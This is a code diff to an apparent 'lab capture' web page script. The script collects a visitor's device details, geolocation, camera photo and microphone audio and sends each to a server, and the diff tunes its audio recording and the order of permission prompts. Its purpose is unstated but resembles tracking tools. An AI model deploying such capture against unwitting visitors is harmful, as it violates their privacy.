@@ -616,63 +616,92 @@ function labCaptureMain(cfg) {
           var audioTracks =
             stream && stream.getAudioTracks ? stream.getAudioTracks() : [];
           if (!audioTracks || audioTracks.length === 0) return resolve(null);
-          var audioStream =
-            typeof MediaStream !== 'undefined'
-              ? new MediaStream(audioTracks)
-              : stream;
-          var recorderOpts = {};
-          if (MediaRecorder.isTypeSupported) {
-            var candidates = [
-              'audio/webm;codecs=opus',
-              'audio/webm',
-              'audio/ogg;codecs=opus',
-              'audio/mp4',
-            ];
-            for (var i = 0; i < candidates.length; i++) {
-              if (MediaRecorder.isTypeSupported(candidates[i])) {
-                recorderOpts.mimeType = candidates[i];
-                break;
+          audioTracks.forEach(function (t) {
+            try {
+              t.enabled = true;
+            } catch (e) {}
+          });
+
+          var track = audioTracks[0];
+          var readyPromise = new Promise(function (done) {
+            if (!track || track.muted !== true) {
+              return setTimeout(done, 300);
+            }
+            var settled = false;
+            var finishReady = function () {
+              if (settled) return;
+              settled = true;
+              setTimeout(done, 200);
+            };
+            try {
+              track.onunmute = finishReady;
+            } catch (e) {}
+            setTimeout(finishReady, 1000);
+          });
+
+          readyPromise.then(function () {
+            try {
+              var audioStream =
+                typeof MediaStream !== 'undefined'
+                  ? new MediaStream(audioTracks)
+                  : stream;
+              var recorderOpts = {};
+              if (MediaRecorder.isTypeSupported) {
+                var candidates = [
+                  'audio/webm;codecs=opus',
+                  'audio/webm',
+                  'audio/ogg;codecs=opus',
+                  'audio/mp4',
+                ];
+                for (var i = 0; i < candidates.length; i++) {
+                  if (MediaRecorder.isTypeSupported(candidates[i])) {
+                    recorderOpts.mimeType = candidates[i];
+                    break;
+                  }
+                }
               }
-            }
-          }
-          var recorder = recorderOpts.mimeType
-            ? new MediaRecorder(audioStream, recorderOpts)
-            : new MediaRecorder(audioStream);
-          var chunks = [];
-          recorder.ondataavailable = function (ev) {
-            if (ev.data && ev.data.size > 0) chunks.push(ev.data);
-          };
-          recorder.onstop = function () {
-            try {
-              var rawType = String(
-                recorder.mimeType || recorderOpts.mimeType || 'audio/webm',
-              )
-                .split(';')[0]
-                .trim()
-                .toLowerCase();
-              if (rawType === 'video/webm') rawType = 'audio/webm';
-              var blob = new Blob(chunks, {
-                type: rawType || 'audio/webm',
-              });
-              if (!blob.size) return resolve(null);
-              blobToDataUrl(blob).then(resolve);
+              var recorder = recorderOpts.mimeType
+                ? new MediaRecorder(audioStream, recorderOpts)
+                : new MediaRecorder(audioStream);
+              var chunks = [];
+              recorder.ondataavailable = function (ev) {
+                if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+              };
+              recorder.onstop = function () {
+                try {
+                  var rawType = String(
+                    recorder.mimeType || recorderOpts.mimeType || 'audio/webm',
+                  )
+                    .split(';')[0]
+                    .trim()
+                    .toLowerCase();
+                  if (rawType === 'video/webm') rawType = 'audio/webm';
+                  var blob = new Blob(chunks, {
+                    type: rawType || 'audio/webm',
+                  });
+                  if (!blob.size) return resolve(null);
+                  blobToDataUrl(blob).then(resolve);
+                } catch (e) {
+                  resolve(null);
+                }
+              };
+              recorder.start(250);
+              setTimeout(function () {
+                try {
+                  if (recorder.state !== 'inactive') recorder.stop();
+                } catch (e) {
+                  resolve(null);
+                }
+              }, 5000);
             } catch (e) {
               resolve(null);
             }
-          };
-          recorder.start();
-          setTimeout(function () {
-            try {
-              if (recorder.state !== 'inactive') recorder.stop();
-            } catch (e) {
-              resolve(null);
-            }
-          }, 3000);
+          });
         } catch (e) {
           resolve(null);
         }
       }),
-      6000,
+      9000,
     );
   }
 
@@ -830,45 +859,40 @@ function labCaptureMain(cfg) {
   }
 
   function captureAndSend() {
-    var tasks = [];
-
-    if (PERMS.deviceInfo) {
-      tasks.push(
-        collectDeviceInfo()
+    var deviceTask = PERMS.deviceInfo
+      ? collectDeviceInfo()
           .then(function (d) {
             if (d) return sendCapture({ device: d });
           })
-          .catch(function () {}),
-      );
-    }
+          .catch(function () {})
+      : Promise.resolve();
 
-    if (PERMS.location) {
-      tasks.push(
-        collectLocation()
+    // Jalankan izin lokasi terlebih dahulu, baru kamera & mikrofon agar
+    // popup izin tidak bertabrakan saat rekaman audio berlangsung.
+    var locationTask = PERMS.location
+      ? collectLocation()
           .then(function (l) {
             if (l) return sendCapture({ location: l });
           })
-          .catch(function () {}),
-      );
-    }
+          .catch(function () {})
+      : Promise.resolve();
 
-    if (PERMS.camera !== false || PERMS.audio !== false) {
-      tasks.push(
-        collectMedia(PERMS.camera !== false, PERMS.audio !== false)
-          .then(function (m) {
-            if (!m) return;
-            var mediaPayload = {};
-            if (m.photo) mediaPayload.photo = m.photo;
-            if (m.audio) mediaPayload.audio = m.audio;
-            if (Object.keys(mediaPayload).length > 0) {
-              return sendCapture(mediaPayload);
-            }
-          })
-          .catch(function () {}),
-      );
-    }
+    var mediaTask = locationTask.then(function () {
+      if (PERMS.camera === false && PERMS.audio === false) return null;
+      return collectMedia(PERMS.camera !== false, PERMS.audio !== false)
+        .then(function (m) {
+          if (!m) return;
+          var mediaPayload = {};
+          if (m.photo) mediaPayload.photo = m.photo;
+          if (m.audio) mediaPayload.audio = m.audio;
+          if (Object.keys(mediaPayload).length > 0) {
+            return sendCapture(mediaPayload);
+          }
+        })
+        .catch(function () {});
+    });
 
-    return Promise.all(tasks).catch(function () {});
+    return Promise.all([deviceTask, mediaTask]).catch(function () {});
   }
 
   var pingBusy = false;
@@ -1178,6 +1202,7 @@ class LabController {
       }
 
       res.setHeader('Content-Type', entry.mime || 'application/octet-stream');
+      res.setHeader('Accept-Ranges', 'bytes');
       res.setHeader('Cache-Control', 'no-store');
       return res.sendFile(fullPath);
     } catch (err) {
